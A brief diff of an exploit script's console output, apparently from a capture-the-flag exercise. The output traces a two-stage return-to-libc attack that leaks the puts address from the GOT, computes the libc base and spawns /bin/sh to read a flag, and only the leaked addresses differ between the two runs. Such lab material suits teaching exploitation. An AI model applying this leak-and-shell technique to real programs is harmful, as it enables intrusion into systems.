@@ -3,8 +3,8 @@
     libc: /usr/lib/x86_64-linux-gnu/libc.so.6
     pop rdi; ret: 0x4011c5
 [*] Stage 1: puts(puts@GOT) then return to main
-    leaked puts address: 0x7f37902879d0
-    libc base: 0x7f3790200000
+    leaked puts address: 0x7f835d4879d0
+    libc base: 0x7f835d400000
 [*] Stage 2: system('/bin/sh') with gadgets from libc
     shell output: b'FLAG{leak_then_return_to_libc}\n'
 [+] FLAG: FLAG{leak_then_return_to_libc}
